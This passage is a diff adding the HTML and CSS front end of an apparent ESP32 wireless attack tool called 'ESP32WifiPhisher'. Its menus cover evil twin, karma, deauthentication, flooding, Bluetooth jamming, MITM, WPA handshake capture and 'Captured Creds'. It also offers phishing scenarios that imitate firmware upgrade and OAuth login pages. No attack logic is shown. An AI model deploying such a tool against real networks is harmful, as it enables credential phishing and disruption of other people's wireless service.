@@ -1,0 +1,2561 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ESP32WifiPhisher</title>
+    <style>
+        :root {
+            --bg-color: #0f0f0f;
+            --sidebar-bg: #141414;
+            --card-bg: #1e1e1e;
+            --text-main: #e0e0e0;
+            --text-muted: #6c757d;
+            --accent: #00e676;
+            --accent-dim: rgba(0, 230, 118, 0.1);
+            --danger: #ff5252;
+            --border: #333;
+            --terminal-bg: #000000;
+        }
+
+        body {
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: var(--bg-color);
+            color: var(--text-main);
+            display: flex;
+            height: 100vh;
+            overflow: hidden;
+        }
+
+        /* --- SIDEBAR --- */
+        .sidebar {
+            width: 260px;
+            background-color: var(--sidebar-bg);
+            display: flex;
+            flex-direction: column;
+            border-right: 1px solid var(--border);
+            z-index: 1000;
+            transition: transform 0.3s ease;
+        }
+
+        .brand {
+            padding: 25px 20px;
+            font-size: 1.4rem;
+            font-weight: 800;
+            color: var(--accent);
+            letter-spacing: 1px;
+            border-bottom: 1px solid var(--border);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            text-shadow: 0 0 10px rgba(0, 230, 118, 0.4);
+        }
+
+        .menu {
+            flex: 1;
+            overflow-y: auto;
+            padding: 20px 0;
+        }
+
+        .menu-category {
+            padding: 20px 25px 8px 25px;
+            font-size: 0.75rem;
+            font-weight: 700;
+            text-transform: uppercase;
+            color: var(--text-muted);
+            letter-spacing: 1.2px;
+            user-select: none;
+        }
+
+        .menu-item {
+            padding: 12px 25px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            color: #bbb;
+            transition: all 0.2s ease;
+            border-left: 3px solid transparent;
+        }
+
+        .menu-item:hover {
+            background-color: rgba(255, 255, 255, 0.05);
+            color: white;
+        }
+
+        .menu-item.active {
+            background-color: var(--accent-dim);
+            color: var(--accent);
+            border-left: 3px solid var(--accent);
+        }
+
+        .menu-item svg {
+            width: 20px;
+            height: 20px;
+            margin-right: 15px;
+            fill: currentColor;
+        }
+
+        /* --- MAIN CONTENT --- */
+        .main-content {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            background-color: var(--bg-color);
+            position: relative;
+        }
+
+        /* --- TOP BAR --- */
+        .top-bar {
+            height: 60px;
+            background-color: var(--sidebar-bg);
+            border-bottom: 1px solid var(--border);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 25px;
+        }
+
+        .page-title {
+            font-weight: 600;
+            font-size: 1.1rem;
+        }
+
+        .status-indicators {
+            display: flex;
+            gap: 15px;
+            font-size: 0.9rem;
+            align-items: center;
+        }
+
+        /* RAM Bar Style */
+        .ram-container {
+            display: flex;
+            flex-direction: column;
+            width: 100px;
+        }
+
+        .ram-text {
+            font-size: 0.75rem;
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 2px;
+            color: #aaa;
+        }
+
+        .progress-bg {
+            width: 100%;
+            height: 4px;
+            background: #333;
+            border-radius: 2px;
+            overflow: hidden;
+        }
+
+        .progress-fill {
+            height: 100%;
+            background: var(--accent);
+            width: 0%;
+            transition: width 0.5s ease;
+            box-shadow: 0 0 8px var(--accent);
+        }
+
+        .status-badge {
+            background: #333;
+            padding: 4px 10px;
+            border-radius: 4px;
+            font-size: 0.8rem;
+            border: 1px solid #444;
+        }
+
+        .status-value {
+            color: var(--accent);
+            font-weight: bold;
+        }
+
+        .mobile-toggle {
+            display: none;
+            cursor: pointer;
+            font-size: 1.5rem;
+            color: white;
+        }
+
+        /* --- VIEWS --- */
+        .view-container {
+            flex: 1;
+            padding: 30px;
+            overflow-y: auto;
+            display: none;
+            padding-bottom: 150px;
+            /* Space for terminal */
+        }
+
+        .view-container.active {
+            display: block;
+            animation: fadeIn 0.3s;
+        }
+
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: translateY(10px);
+            }
+
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        h2 {
+            color: white;
+            border-bottom: 1px solid var(--border);
+            padding-bottom: 15px;
+            margin-top: 0;
+            font-weight: 300;
+            letter-spacing: 1px;
+        }
+
+        /* --- CARDS & UI --- */
+        .card {
+            background-color: var(--card-bg);
+            padding: 20px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            border: 1px solid var(--border);
+            box-shadow: 0 4px 6px rgba(0, 0, 0, 0.3);
+        }
+
+        .stat-number {
+            font-size: 2rem;
+            font-weight: bold;
+            color: white;
+            text-shadow: 0 0 10px rgba(255, 255, 255, 0.1);
+        }
+
+        .stat-label {
+            color: #aaa;
+            font-size: 0.8rem;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            margin-bottom: 5px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #aaa;
+            font-size: 0.85rem;
+            margin-top: 15px;
+            text-transform: uppercase;
+        }
+
+        input,
+        select,
+        textarea {
+            width: 100%;
+            padding: 12px;
+            background-color: #121212;
+            border: 1px solid #444;
+            color: white;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-family: 'Courier New', monospace;
+            transition: border 0.2s;
+        }
+
+        input:focus,
+        select:focus,
+        textarea:focus {
+            outline: none;
+            border-color: var(--accent);
+        }
+
+        .btn-group {
+            display: flex;
+            gap: 10px;
+            margin-top: 20px;
+        }
+
+        button {
+            background-color: var(--accent);
+            color: #000;
+            padding: 12px 24px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font-weight: 700;
+            text-transform: uppercase;
+            font-size: 0.8rem;
+            letter-spacing: 1px;
+            transition: all 0.2s;
+        }
+
+        button:hover {
+            filter: brightness(1.1);
+            box-shadow: 0 0 15px var(--accent-dim);
+        }
+
+        button:active {
+            transform: scale(0.98);
+        }
+
+        button.danger {
+            background-color: var(--danger);
+            color: white;
+        }
+
+        button.danger:hover {
+            box-shadow: 0 0 15px rgba(255, 82, 82, 0.2);
+        }
+
+        button.secondary {
+            background-color: #333;
+            color: white;
+            border: 1px solid #444;
+        }
+
+        .wifi-table {
+            width: 100%;
+            border-collapse: collapse;
+            font-size: 0.9rem;
+            color: #ccc;
+            white-space: nowrap;
+        }
+
+        .wifi-table th {
+            text-align: left;
+            padding: 12px;
+            border-bottom: 2px solid #444;
+            color: #888;
+            text-transform: uppercase;
+            font-size: 0.75rem;
+        }
+
+        .wifi-table td {
+            border-bottom: 1px solid #333;
+            padding: 12px;
+        }
+
+        .wifi-table tr:hover {
+            background-color: #2a2a2a;
+        }
+
+        /* --- TERMINAL WINDOW (New) --- */
+        .terminal-panel {
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            height: 140px;
+            background-color: var(--terminal-bg);
+            border-top: 1px solid var(--accent);
+            padding: 10px;
+            font-family: 'Courier New', monospace;
+            font-size: 0.85rem;
+            color: #0f0;
+            overflow-y: auto;
+            z-index: 500;
+            box-shadow: 0 -5px 20px rgba(0, 0, 0, 0.5);
+        }
+
+        .log-entry {
+            margin: 2px 0;
+        }
+
+        .log-time {
+            color: #666;
+            margin-right: 10px;
+        }
+
+        .log-info {
+            color: #00e676;
+        }
+
+        .log-error {
+            color: #ff5252;
+        }
+
+        .log-success {
+            color: #00e676;
+            font-weight: bold;
+            text-shadow: 0 0 5px rgba(0, 230, 118, 0.5);
+        }
+
+        .log-warning {
+            color: #ffab40;
+        }
+
+        /* --- TOAST NOTIFICATION (New) --- */
+        .toast {
+            position: absolute;
+            top: 80px;
+            right: 20px;
+            background-color: #333;
+            border-left: 4px solid var(--accent);
+            padding: 15px 20px;
+            border-radius: 4px;
+            color: white;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.5);
+            transform: translateX(200%);
+            transition: transform 0.3s cubic-bezier(0.68, -0.55, 0.27, 1.55);
+            z-index: 2000;
+        }
+
+        .toast.show {
+            transform: translateX(0);
+        }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            .sidebar {
+                position: absolute;
+                height: 100%;
+                transform: translateX(-100%);
+                box-shadow: 5px 0 15px rgba(0, 0, 0, 0.5);
+            }
+
+            .sidebar.open {
+                transform: translateX(0);
+            }
+
+            .mobile-toggle {
+                display: block;
+            }
+
+            .view-container {
+                padding: 15px;
+                padding-bottom: 160px;
+            }
+
+            .status-indicators {
+                display: none;
+            }
+
+            /* --- EFFECTIVENESS BADGES --- */
+            .impact-badge {
+                display: inline-block;
+                padding: 4px 12px;
+                border-radius: 4px;
+                font-size: 0.75rem;
+                font-weight: 800;
+                text-transform: uppercase;
+                letter-spacing: 1px;
+                margin-bottom: 8px;
+                border: 1px solid rgba(255, 255, 255, 0.2);
+            }
+
+            .impact-low {
+                background-color: rgba(108, 117, 125, 0.2);
+                color: #adb5bd;
+                border-color: #adb5bd;
+            }
+
+            .impact-medium {
+                background-color: rgba(255, 171, 64, 0.2);
+                color: #ffab40;
+                border-color: #ffab40;
+            }
+
+            .impact-high {
+                background-color: rgba(255, 82, 82, 0.2);
+                color: #ff5252;
+                border-color: #ff5252;
+            }
+
+            .impact-critical {
+                background-color: rgba(255, 0, 0, 0.3);
+                color: #ff0000;
+                border-color: #ff0000;
+                box-shadow: 0 0 10px rgba(255, 0, 0, 0.4);
+                animation: pulse-red 2s infinite;
+            }
+
+            @keyframes pulse-red {
+                0% {
+                    box-shadow: 0 0 5px rgba(255, 0, 0, 0.2);
+                }
+
+                50% {
+                    box-shadow: 0 0 15px rgba(255, 0, 0, 0.6);
+                }
+
+                100% {
+                    box-shadow: 0 0 5px rgba(255, 0, 0, 0.2);
+                }
+            }
+
+            /* Hide status on mobile top bar */
+        }
+    </style>
+</head>
+
+<body>
+
+    <div class="sidebar" id="sidebar">
+        <div class="brand">
+            <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor">
+                <path
+                    d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z" />
+            </svg>
+            <span>ESP32 AUDIT</span>
+        </div>
+        <div class="menu">
+            <div
+                style="padding: 0 25px 15px 25px; color: #ff0000; font-size: 0.9rem; font-weight: 800; letter-spacing: 2px; text-transform: uppercase;">
+                Made by Talha
+            </div>
+            <div class="menu-category">Dashboard</div>
+            <div class="menu-item active" onclick="showView('view-home', this)">
+                <svg viewBox="0 0 24 24">
+                    <path d="M10 20v-6h4v6h5v-8h3L12 3 2 12h3v8z" />
+                </svg> Status Overview
+            </div>
+            <div class="menu-category">WiFi Modules</div>
+            <div class="menu-item" onclick="showView('view-sniffer', this)">
+                <svg viewBox="0 0 24 24">
+                    <path
+                        d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 17.93c-3.95-.49-7-3.85-7-7.93 0-.62.08-1.21.21-1.79L9 15v1c0 1.1.9 2 2 2v1.93zm6.9-2.54c-.26-.81-1-1.39-1.9-1.39h-1v-3c0-.55-.45-1-1-1H8v-2h2c.55 0 1-.45 1-1V7h2c1.1 0 2-.9 2-2v-.41c2.93 1.19 5 4.06 5 7.41 0 2.08-.8 3.97-2.1 5.39z" />
+                </svg> Packet Analyzer
+            </div>
+            <div class="menu-item" onclick="showView('view-scan', this)">
+                <svg viewBox="0 0 24 24">
+                    <path
+                        d="M12.01 21.49L23.64 7c-.45-.34-4.93-4-11.64-4C5.28 3 .81 6.66.36 7l11.63 14.49.01.01.01-.01z" />
+                </svg> Scanner & Sniff
+            </div>
+            <div class="menu-item" onclick="showView('view-eviltwin', this)">
+                <svg viewBox="0 0 24 24">
+                    <path
+                        d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08 1.99 0 5.97 1.09 6 3.08-1.29 1.94-3.5 3.22-6 3.22z" />
+                </svg> Evil Twin Attack
+            </div>
+            <div class="menu-category">Infiltration & MITM</div>
+            <div class="menu-item" onclick="showView('view-mitm', this)">
+                <svg viewBox="0 0 24 24">
+                    <path
+                        d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 18c-4.41 0-8-3.59-8-8s3.59-8 8-8 8 3.59 8 8-3.59 8-8 8zm-5.5-2.5l7.5-7.5M7 11h2v2H7v-2zm8 0h2v2h-2v-2z" />
+                </svg> MITM Attack
+            </div>
+            <div class="menu-category">Attack Vectors</div>
+            <div class="menu-item" onclick="showView('view-karma', this)">
+                <svg viewBox="0 0 24 24">
+                    <path
+                        d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 17.93c-3.95-.49-7-3.85-7-7.93 0-.62.08-1.21.21-1.79L9 15v1c0 1.1.9 2 2 2v1.93zm6.9-2.54c-.26-.81-1-1.39-1.9-1.39h-1v-3c0-.55-.45-1-1-1H8v-2h2c.55 0 1-.45 1-1V7h2c1.1 0 2-.9 2-2v-.41c2.93 1.19 5 4.06 5 7.41 0 2.08-.8 3.97-2.1 5.39z" />
+                </svg> Karma Attack
+            </div>
+            <div class="menu-item" onclick="showView('view-deauth', this)">
+                <svg viewBox="0 0 24 24">
+                    <path
+                        d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zM4 12c0-4.42 3.58-8 8-8 1.85 0 3.55.63 4.9 1.69L5.69 16.9C4.63 15.55 4 13.85 4 12zm8 8c-1.85 0-3.55-.63-4.9-1.69L18.31 7.1C19.37 8.45 20 10.15 20 12c0 4.42-3.58 8-8 8z" />
+                </svg> Deauther
+            </div>
+            <div class="menu-item" onclick="showView('view-flood', this)">
+                <svg viewBox="0 0 24 24">
+                    <path
+                        d="M12 3c-4.97 0-9 4.03-9 9s4.03 9 9 9 9-4.03 9-9-4.03-9-9-9zm0 16c-3.87 0-7-3.13-7-7s3.13-7 7-7 7 3.13 7 7-3.13 7-7 7zm1-11h-2v3H8v2h3v3h2v-3h3v-2h-3V8z" />
+                </svg> Wifi Flood
+            </div>
+            <div class="menu-category">Bluetooth Ops</div>
+            <div class="menu-item" onclick="showView('view-bt', this)">
+                <svg viewBox="0 0 24 24">
+                    <path d="M7,7L12,12L7,17M13,7L18,12L13,17" />
+                </svg> BT Jammer & Scan
+            </div>
+            <div class="menu-category">System</div>
+            <div class="menu-item" onclick="showView('view-passwords', this)">
+                <svg viewBox="0 0 24 24">
+                    <path
+                        d="M12.65 10C11.83 7.67 9.61 6 7 6c-3.31 0-6 2.69-6 6s2.69 6 6 6c2.61 0 4.83-1.67 5.65-4H17v4h4v-4h2v-4H12.65zM7 14c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2z" />
+                </svg> Captured Creds
+            </div>
+            <div class="menu-item" onclick="showView('view-settings', this)">
+                <svg viewBox="0 0 24 24">
+                    <path
+                        d="M19.14 12.94c.04-.3.06-.61.06-.94 0-.32-.02-.64-.07-.94l2.03-1.58c.18-.14.23-.41.12-.61l-1.92-3.32c-.12-.22-.37-.29-.59-.22l-2.39.96c-.5-.38-1.03-.7-1.62-.94l-.36-2.54c-.04-.24-.24-.41-.48-.41h-3.84c-.24 0-.43.17-.47.41l-.36 2.54c-.59.24-1.13.57-1.62.94l-2.39-.96c-.22-.08-.47 0-.59.22L2.74 8.87c-.12.21-.08.47.12.61l2.03 1.58c-.05.3-.09.63-.09.94s.02.64.07.94l-2.03 1.58c-.18.14-.23.41-.12.61l1.92 3.32c.12.22.37.29.59.22l2.39-.96c.5.38 1.03.7 1.62.94l.36 2.54c.05.24.24.41.48.41h3.84c.24 0 .44-.17.47-.41l.36-2.54c.59-.24 1.13-.58 1.62-.94l2.39.96c.22.08.47 0 .59-.22l1.92-3.32c.12-.22.07-.47-.12-.61l-2.01-1.58zM12 15.6c-1.98 0-3.6-1.62-3.6-3.6s1.62-3.6 3.6-3.6 3.6 1.62 3.6 3.6-1.62 3.6-3.6 3.6z" />
+                </svg> Configuration
+            </div>
+        </div>
+    </div>
+
+    <div class="main-content">
+        <div class="top-bar">
+            <div class="mobile-toggle" onclick="toggleSidebar()">
+                <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M3 18h18v-2H3v2zm0-5h18v-2H3v2zm0-7v2h18V6H3z" />
+                </svg>
+            </div>
+            <div class="page-title" id="page-title">Status Overview</div>
+
+            <div class="status-indicators">
+                <div class="status-badge">UPTIME <span class="status-value" id="uptime-val">--:--:--</span></div>
+
+                <div class="ram-container">
+                    <div class="ram-text"><span>RAM</span> <span id="ram-text-val">0%</span></div>
+                    <div class="progress-bg">
+                        <div class="progress-fill" id="ram-bar" style="width: 0%"></div>
+                    </div>
+                </div>
+                <div class="status-badge">SD <span class="status-value" id="status-sd">--</span></div>
+            </div>
+        </div>
+
+        <div id="toast" class="toast">Notification Message</div>
+
+        <div id="view-home" class="view-container active">
+            <div
+                style="display: flex; justify-content: space-between; align-items: flex-end; border-bottom: 1px solid #333; padding-bottom: 10px; margin-bottom: 20px;">
+                <h2 style="border:none; padding:0; margin:0;">Dashboard <span
+                        style="color: var(--danger); font-size: 0.8rem; vertical-align: middle; margin-left: 10px; font-weight: 900; letter-spacing: 1px;">MADE
+                        BY TALHA</span></h2>
+                <div id="global-status-badge"
+                    style="background:#333; color:#aaa; padding:5px 12px; border-radius:4px; font-size:0.8rem; font-weight:bold; border:1px solid #444;">
+                    SYSTEM IDLE
+                </div>
+            </div>
+
+            <div style="display: grid; grid-template-columns: repeat(3, 1fr); gap: 15px; margin-bottom: 25px;">
+                <div id="mod-et"
+                    style="background:#121212; border:1px solid #333; padding:15px; border-radius:6px; text-align:center; transition:all 0.3s;">
+                    <div style="font-size:0.75rem; color:#666; font-weight:bold;">EVIL TWIN</div>
+                    <div class="mod-status" style="font-size:1rem; font-weight:bold; color:#444; margin-top:5px;">
+                        INACTIVE</div>
+                </div>
+                <div id="mod-deauth"
+                    style="background:#121212; border:1px solid #333; padding:15px; border-radius:6px; text-align:center; transition:all 0.3s;">
+                    <div style="font-size:0.75rem; color:#666; font-weight:bold;">DEAUTHER</div>
+                    <div class="mod-status" style="font-size:1rem; font-weight:bold; color:#444; margin-top:5px;">
+                        INACTIVE</div>
+                </div>
+                <div id="mod-karma"
+                    style="background:#121212; border:1px solid #333; padding:15px; border-radius:6px; text-align:center; transition:all 0.3s;">
+                    <div style="font-size:0.75rem; color:#666; font-weight:bold;">KARMA</div>
+                    <div class="mod-status" style="font-size:1rem; font-weight:bold; color:#444; margin-top:5px;">
+                        INACTIVE</div>
+                </div>
+            </div>
+
+            <div style="display: grid; grid-template-columns: repeat(auto-fit, minmax(300px, 1fr)); gap: 20px;">
+
+                <div class="card" style="border-top: 3px solid var(--accent); position: relative;">
+                    <div class="stat-label">PRIMARY TARGET INFO</div>
+
+                    <div style="margin-top: 15px;">
+                        <div style="display:flex; justify-content:space-between; align-items:flex-end;">
+                            <div id="home-ssid"
+                                style="font-size: 1.5rem; font-weight: bold; color: white; line-height:1.2; word-break: break-all;">
+                                No Target</div>
+                            <div id="home-rssi"
+                                style="font-size: 0.9rem; color: #666; font-weight:bold; white-space: nowrap;">-- dBm
+                            </div>
+                        </div>
+
+                        <div
+                            style="margin-top:15px; display:grid; grid-template-columns: 1fr 1fr; gap:10px; font-size:0.85rem;">
+                            <div style="background:#121212; padding:10px; border-radius:4px; border:1px solid #333;">
+                                <span style="color:#666; display:block; font-size:0.65rem; margin-bottom:2px;">MAC
+                                    ADDRESS</span>
+                                <span id="home-bssid"
+                                    style="font-family:monospace; color:#ccc; letter-spacing:1px;">--:--:--:--:--:--</span>
+                            </div>
+                            <div style="background:#121212; padding:10px; border-radius:4px; border:1px solid #333;">
+                                <span
+                                    style="color:#666; display:block; font-size:0.65rem; margin-bottom:2px;">VENDOR</span>
+                                <span id="home-vendor" style="color:#ccc;">--</span>
+                            </div>
+                            <div style="background:#121212; padding:10px; border-radius:4px; border:1px solid #333;">
+                                <span
+                                    style="color:#666; display:block; font-size:0.65rem; margin-bottom:2px;">CHANNEL</span>
+                                <span id="home-ch"
+                                    style="color:var(--accent); font-weight:bold; font-size:1.1rem;">--</span>
+                            </div>
+                            <div style="background:#121212; padding:10px; border-radius:4px; border:1px solid #333;">
+                                <span
+                                    style="color:#666; display:block; font-size:0.65rem; margin-bottom:2px;">SECURITY</span>
+                                <span id="home-auth" style="color:#ccc;">--</span>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="card" style="border-top: 3px solid #ff5252;">
+                    <div class="stat-label">INTELLIGENCE & CAPTURE</div>
+
+                    <div style="margin-top:20px; display:flex; flex-direction:column; gap:15px;">
+                        <div
+                            style="display:flex; align-items:center; justify-content:space-between; padding-bottom:10px; border-bottom:1px solid #333;">
+                            <div>
+                                <div style="font-size:0.85rem; font-weight:bold; color:#fff;">WPA Handshake</div>
+                                <div style="font-size:0.75rem; color:#888;">Hash collection</div>
+                            </div>
+                            <div id="home-hs-badge"
+                                style="background:#222; color:#555; padding:4px 10px; border-radius:4px; font-size:0.7rem; font-weight:bold; letter-spacing:1px;">
+                                WAITING
+                            </div>
+                        </div>
+
+                        <div
+                            style="display:flex; align-items:center; justify-content:space-between; padding-bottom:10px; border-bottom:1px solid #333;">
+                            <div>
+                                <div style="font-size:0.85rem; font-weight:bold; color:#fff;">5GHz Twin</div>
+                                <div style="font-size:0.75rem; color:#888;">Dual-band AP detection</div>
+                            </div>
+                            <div id="home-5g-badge"
+                                style="background:#222; color:#555; padding:4px 10px; border-radius:4px; font-size:0.7rem; font-weight:bold; letter-spacing:1px;">
+                                SCANNING
+                            </div>
+                        </div>
+
+                        <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-top: 5px;">
+                            <div style="text-align:center; background:#1a1a1a; padding:10px; border-radius:4px;">
+                                <div id="home-clients" style="font-size: 1.5rem; font-weight:bold; color: #fff;">0</div>
+                                <div style="font-size: 0.7rem; color: #00bcd4; font-weight:bold;">CLIENTS</div>
+                            </div>
+                            <div style="text-align:center; background:#1a1a1a; padding:10px; border-radius:4px;">
+                                <div id="home-aps" style="font-size: 1.5rem; font-weight:bold; color: #fff;">0</div>
+                                <div style="font-size: 0.7rem; color: #aaa; font-weight:bold;">NETWORKS</div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="card" style="border-top: 3px solid #00e676;">
+                    <div class="stat-label">PACKET INJECTION HEALTH</div>
+
+                    <div style="margin-top: 20px;">
+                        <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 15px; margin-bottom: 20px;">
+                            <div style="text-align: center; background: #151515; padding: 10px; border-radius: 4px;">
+                                <div id="stat-tx-sent" style="font-size: 1.8rem; font-weight: bold; color: white;">0
+                                </div>
+                                <div style="font-size: 0.7rem; color: #aaa; letter-spacing: 1px;">SENT</div>
+                            </div>
+                            <div style="text-align: center; background: #151515; padding: 10px; border-radius: 4px;">
+                                <div id="stat-tx-drop" style="font-size: 1.8rem; font-weight: bold; color: #ff5252;">0
+                                </div>
+                                <div style="font-size: 0.7rem; color: #aaa; letter-spacing: 1px;">DROPPED</div>
+                            </div>
+                        </div>
+
+                        <div
+                            style="display: flex; justify-content: space-between; font-size: 0.75rem; color: #aaa; margin-bottom: 5px;">
+                            <span>INJECTION QUALITY</span>
+                            <span id="stat-quality-perc">100%</span>
+                        </div>
+                        <div class="progress-bg" style="background: #333; height: 6px;">
+                            <div id="stat-quality-bar" class="progress-fill" style="width: 100%; background: #00e676;">
+                            </div>
+                        </div>
+                        <div id="stat-message"
+                            style="font-size: 0.7rem; color: #666; margin-top: 8px; font-style: italic;">
+                            System idle.
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div id="view-sniffer" class="view-container">
+            <h2>Live Packet Analyzer</h2>
+
+            <div class="card">
+                <label
+                    style="color:var(--accent); border-bottom:1px solid #333; padding-bottom:5px; margin-bottom:15px; margin-top:0;">CAPTURE
+                    CONFIGURATION</label>
+
+                <div
+                    style="display:grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap:15px; margin-bottom:20px;">
+                    <div>
+                        <label>Frequency</label>
+                        <div style="display:flex; gap:10px; align-items:center;">
+                            <select id="sniff-chan" style="flex:1;">
+                            </select>
+                            <div
+                                style="display:flex; align-items:center; gap:5px; background:#121212; padding:8px; border:1px solid #444; border-radius:4px; height: 42px; box-sizing: border-box;">
+                                <input type="checkbox" id="sniff-hop" style="width:auto; margin:0;">
+                                <span style="font-size:0.8rem; color:#aaa; font-weight:bold;">HOP</span>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div>
+                        <label>Main Frame Type</label>
+                        <select id="sniff-type" onchange="updateSubtypes()">
+                            <option value="0">ALL TRAFFIC</option>
+                            <option value="1">MANAGEMENT</option>
+                            <option value="2">CONTROL</option>
+                            <option value="3">DATA</option>
+                        </select>
+                    </div>
+
+                    <div>
+                        <label>Subtype Filter</label>
+                        <select id="sniff-subtype" disabled>
+                            <option value="0">All Subtypes</option>
+                        </select>
+                    </div>
+                </div>
+
+                <label
+                    style="color:var(--accent); border-bottom:1px solid #333; padding-bottom:5px; margin-bottom:15px;">DISPLAY
+                    FILTERS</label>
+
+                <div
+                    style="display:grid; grid-template-columns: repeat(auto-fit, minmax(140px, 1fr)); gap:10px; margin-bottom:15px;">
+                    <input type="text" id="disp-filter-src" placeholder="Source MAC">
+                    <input type="text" id="disp-filter-dst" placeholder="Dest MAC">
+                    <input type="text" id="disp-filter-ssid" placeholder="SSID / Info">
+                    <input type="number" id="disp-filter-rssi" placeholder="Min RSSI (-90)" value="-95">
+                </div>
+
+                <div class="btn-group">
+                    <button onclick="startCapture()" id="btn-sniff-start">
+                        <svg style="width:16px; height:16px; vertical-align:middle; margin-right:5px;"
+                            viewBox="0 0 24 24">
+                            <path fill="currentColor" d="M8 5v14l11-7z" />
+                        </svg> START
+                    </button>
+
+                    <button class="danger" onclick="stopCapture()" id="btn-sniff-stop" disabled
+                        style="opacity:0.5; cursor:not-allowed;">
+                        <svg style="width:16px; height:16px; vertical-align:middle; margin-right:5px;"
+                            viewBox="0 0 24 24">
+                            <path fill="currentColor" d="M6 6h12v12H6z" />
+                        </svg> STOP
+                    </button>
+
+                    <button class="secondary" onclick="togglePause()" id="btn-sniff-pause">PAUSE VIEW</button>
+                    <button class="secondary" onclick="clearSnifferTable()">CLEAR</button>
+                </div>
+
+                <div style="margin-top:5px; font-size:0.8rem; color:#666; text-align:right;">
+                    Rx: <span id="pkt-total-count">0</span> | Shown: <span id="pkt-display-count">0</span>
+                </div>
+            </div>
+
+            <div class="card" style="padding:0; overflow-x:auto; height: 500px; overflow-y: scroll;">
+                <table class="wifi-table" style="font-family: 'Courier New', monospace; font-size: 0.8rem;">
+                    <thead style="position: sticky; top: 0; background: #1e1e1e; z-index: 10;">
+                        <tr>
+                            <th style="width:40px">Ch</th>
+                            <th style="width:50px">dBm</th>
+                            <th style="width:60px">Type</th>
+                            <th style="width:100px">Subtype</th>
+                            <th style="width:130px">Source</th>
+                            <th style="width:130px">Destination</th>
+                            <th style="width:40px">Len</th>
+                            <th>Info</th>
+                        </tr>
+                    </thead>
+                    <tbody id="sniffer-body"></tbody>
+                </table>
+            </div>
+        </div>
+
+        <div id="view-scan" class="view-container">
+            <h2>WiFi Scanner</h2>
+            <div class="card">
+                <p style="margin-top:0;">Scan for nearby Access Points to select a target.</p>
+                <div class="btn-group">
+                    <button onclick="scanNetworks()">Start Scan</button>
+                </div>
+            </div>
+            <div id="network-list" class="card" style="padding:0; overflow-x:auto;">
+                <table class="wifi-table">
+                    <thead>
+                        <tr>
+                            <th>SSID</th>
+                            <th>Vendor</th>
+                            <th>RSSI</th>
+                            <th>CH</th>
+                            <th>BSSID</th>
+                            <th>Sec</th>
+                            <th>Action</th>
+                        </tr>
+                    </thead>
+                    <tbody id="wifi-networks-body">
+                        <tr>
+                            <td colspan="6" style="text-align:center; padding: 20px;">No scan data</td>
+                        </tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+
+        <div id="view-eviltwin" class="view-container">
+            <h2>Evil Twin Attack</h2>
+            <div class="card">
+                <label>ATTACK SCENARIO</label>
+                <select id="attack-scenario">
+                    <option value="0">Firmware Upgrade</option>
+                    <option value="1">Fake Network Manager</option>
+                    <option value="2">OAuth Login</option>
+                </select>
+
+                <div
+                    style="margin-top: 20px; border: 1px dashed #444; padding: 15px; border-radius: 4px; background:#181818;">
+                    <label style="margin-top:0;">TARGET DETAILS</label>
+                    <div style="font-size: 1.2rem; color: var(--accent); font-weight:bold;" id="current-target-ssid">No
+                        Target Selected</div>
+                    <div style="font-family:monospace; color: #666;" id="current-target-bssid">--:--:--:--:--:--</div>
+                </div>
+
+                <div class="btn-group">
+                    <button class="danger" onclick="startEvilTwin()">LAUNCH ATTACK</button>
+                    <button class="secondary" onclick="stopEvilTwin()">TERMINATE</button>
+                </div>
+            </div>
+        </div>
+
+        <div id="view-karma" class="view-container">
+            <h2>Karma Probe Scanner</h2>
+
+            <div class="card">
+                <label>1. PHISHING SCENARIO</label>
+                <select id="karma-scenario">
+                    <option value="0">Firmware Upgrade</option>
+                    <option value="1">Fake Network Manager</option>
+                    <option value="2">OAuth Login</option>
+                </select>
+
+                <p style="margin-top:15px; font-size:0.9rem; color:#aaa;">
+                    2. Scan for devices probing for known networks.
+                </p>
+
+                <div class="btn-group">
